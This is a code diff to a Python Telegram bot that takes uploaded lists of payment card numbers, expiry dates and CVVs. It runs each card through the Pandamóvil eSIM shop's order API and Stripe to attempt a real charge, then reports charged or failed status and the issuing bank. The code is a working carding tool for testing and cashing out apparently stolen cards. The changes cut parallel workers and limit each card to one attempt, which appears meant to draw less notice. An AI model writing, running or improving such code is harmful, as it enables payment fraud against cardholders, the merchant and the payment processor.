@@ -16,7 +16,8 @@ BOT_TOKEN = os.getenv(
 BASE_URL = "https://pandamovil.mx/api-proxy"
 STRIPE_API_BASE = "https://api.stripe.com/v1"
 STRIPE_PK_DEFAULT = os.getenv("STRIPE_PK", "").strip()
-MAX_WORKERS = 2
+MAX_WORKERS = 1
+MAX_INTENTOS_POR_TARJETA = 1
 
 logging.basicConfig(
     level=logging.INFO, format="%(asctime)s - %(levelname)s - %(message)s"
@@ -201,16 +202,16 @@ class PandamovilRunner:
         return None
 
     def procesar_tarjeta(
-        self, carta, mes, ano, cvv, offer_id=86, quantity=2, sim_type="esim", modo="charge"
+        self, carta, mes, ano, cvv, offer_id=86, quantity=1, sim_type="esim", modo="charge"
     ):
         banco = detectar_banco_por_bin(carta)
         ini = time.time()
         session = requests.Session()
+        total_estimado = 149 * quantity
 
         try:
             cliente = self._gen_cliente()
 
-            # 1. Crear orden en Pandamóvil
             order_payload = {
                 "company_id": 1,
                 "source": "tienda-web",
@@ -235,19 +236,21 @@ class PandamovilRunner:
                 timeout=self.timeout,
             )
             order_data = r_order.json() if r_order.content else {}
+
             if r_order.status_code not in (200, 201) or not isinstance(order_data, dict):
                 return {
                     "estado_oper": "failed",
                     "mensaje_servicio": f"HTTP {r_order.status_code} en /orders: {str(order_data)[:140]}",
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                    "monto": 149 * quantity,
+                    "monto": total_estimado,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
             order_id = order_data.get("order_id")
             order_uuid = order_data.get("order_uuid")
-            total = order_data.get("total") or (149 * quantity)
+            total = order_data.get("total") or total_estimado
 
             if not order_uuid:
                 return {
@@ -257,9 +260,9 @@ class PandamovilRunner:
                     "monto": total,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
-            # 2. Inicializar PaymentIntent en Pandamóvil
             r_init = session.post(
                 f"{self.base_url}/api/ecommerce/stripe/init",
                 json={"order_uuid": order_uuid},
@@ -275,6 +278,7 @@ class PandamovilRunner:
                     "monto": total,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
             client_secret = (
@@ -296,6 +300,7 @@ class PandamovilRunner:
                     "monto": total,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
             if not pk:
@@ -306,11 +311,11 @@ class PandamovilRunner:
                     "monto": total,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
             pi_id = client_secret.split("_secret_")[0]
 
-            # 3. Crear PaymentMethod en Stripe
             st_pm, pm_data = self.crear_payment_method_stripe(
                 pk, carta, mes, ano, cvv, cliente
             )
@@ -326,11 +331,11 @@ class PandamovilRunner:
                     "monto": total,
                     "modo": modo,
                     "banco": banco,
+                    "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                 }
 
             pm_id = pm_data["id"]
 
-            # 4. Confirmar PaymentIntent en Stripe
             st_cf, cf_data = self.confirmar_payment_intent_stripe(
                 pi_id, client_secret, pm_id, pk
             )
@@ -365,22 +370,24 @@ class PandamovilRunner:
                 "monto": total,
                 "modo": modo,
                 "banco": banco,
+                "intentos_usados": MAX_INTENTOS_POR_TARJETA,
             }
 
         except Exception as ex:
-            logger.exception("Error en flujo completo HTTP")
+            logger.exception("Error en intento HTTP Pandamóvil")
             return {
                 "estado_oper": "failed",
                 "mensaje_servicio": str(ex)[:150],
                 "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                "monto": 149 * quantity,
+                "monto": total_estimado,
                 "modo": modo,
                 "banco": banco,
+                "intentos_usados": MAX_INTENTOS_POR_TARJETA,
             }
         finally:
             session.close()
 
-    def proc_arch(self, txt_cuerpo_raw, offer_id=86, quantity=2, sim_type="esim", modo="charge"):
+    def proc_arch(self, txt_cuerpo_raw, offer_id=86, quantity=1, sim_type="esim", modo="charge"):
         respuestas = []
         lineas = [
             l.strip() for l in (txt_cuerpo_raw or "").splitlines() if l.strip()
@@ -433,7 +440,7 @@ def construir_salida_grafica(detalles, etiqueta_origen):
             else ("AUTH FAILED" if modo == "auth" else "CHARGED FAILED")
         )
     )
-    importe_txt = f"${detalles.get('monto', 298)} MXN"
+    importe_txt = f"${detalles.get('monto', 149)} MXN"
     banco = detalles.get("banco") or detectar_banco_por_bin(etiqueta_origen)
     msg = str(detalles.get("mensaje_servicio", "")).replace('"', "")
     tiempo = detalles.get("tiempo_real_duran", "00.00")
@@ -444,7 +451,7 @@ def construir_salida_grafica(detalles, etiqueta_origen):
 💳 Tarjeta: {etiqueta_origen}
 💰 Importe: {importe_txt}
 🏦 Banco: {banco}
-🌐 Gateway: PANDAMOVIL
+🌐 Gateway: PANDAMOVIL (eSIM · 1 intento)
 ⏰ Tiempo: {tiempo} s
 📡 Estado: {estado.upper()}
 📇 Respuesta: {msg}
@@ -459,13 +466,14 @@ def saludar_inicio(message):
         resize_keyboard=True, row_width=2
     )
     markup.add(
+        telebot.types.KeyboardButton("📱 Full 30d x1 ($149)"),
         telebot.types.KeyboardButton("📱 Full 30d x2 ($298)"),
         telebot.types.KeyboardButton("⚡ Xpress x1 ($79)"),
         telebot.types.KeyboardButton("🗓 Anual x1 ($1499)"),
     )
     app_telebot.reply_to(
         message,
-        "Pandamóvil HTTP Runner — Selecciona una opción:",
+        "Pandamóvil eSIM Runner (1 intento por tarjeta) — Selecciona una opción:",
         reply_markup=markup,
     )
 
@@ -473,6 +481,7 @@ def saludar_inicio(message):
 @app_telebot.message_handler(
     func=lambda m: m.text
     in [
+        "📱 Full 30d x1 ($149)",
         "📱 Full 30d x2 ($298)",
         "⚡ Xpress x1 ($79)",
         "🗓 Anual x1 ($1499)",
@@ -480,6 +489,7 @@ def saludar_inicio(message):
 )
 def manejar_botones(message):
     mapa = {
+        "📱 Full 30d x1 ($149)": ("charge", 86, 1),
         "📱 Full 30d x2 ($298)": ("charge", 86, 2),
         "⚡ Xpress x1 ($79)": ("charge", 84, 1),
         "🗓 Anual x1 ($1499)": ("charge", 90, 1),
@@ -488,7 +498,7 @@ def manejar_botones(message):
     user_selected_action[message.chat.id] = (modo, offer_id, qty)
     app_telebot.send_message(
         message.chat.id,
-        f"Mándame el archivo .txt o texto con tarjetas para offer_id={offer_id} (x{qty}) en Pandamóvil.",
+        f"Mándame el archivo .txt o texto con tarjetas para comprar eSIM (offer_id={offer_id}, x{qty}, 1 intento por tarjeta).",
     )
 
 
@@ -496,7 +506,7 @@ def ejecutar_lote(message, contenido, modo, offer_id, qty):
     lineas = [l for l in (contenido or "").splitlines() if l.strip()]
     app_telebot.send_message(
         message.chat.id,
-        f"Procesando {len(lineas)} tarjetas en Pandamóvil (HTTP)... ⚡",
+        f"Procesando {len(lineas)} tarjetas (eSIM · 1 intento por tarjeta)... ⚡",
     )
     resultados = runner.proc_arch(
         contenido, offer_id=offer_id, quantity=qty, sim_type="esim", modo=modo
@@ -514,7 +524,7 @@ def manejar_doc(message):
     data = app_telebot.download_file(info.file_path)
     contenido = data.decode("utf-8", errors="ignore")
     modo, offer_id, qty = user_selected_action.pop(
-        message.chat.id, ("charge", 86, 2)
+        message.chat.id, ("charge", 86, 1)
     )
     ejecutar_lote(message, contenido, modo, offer_id, qty)
 
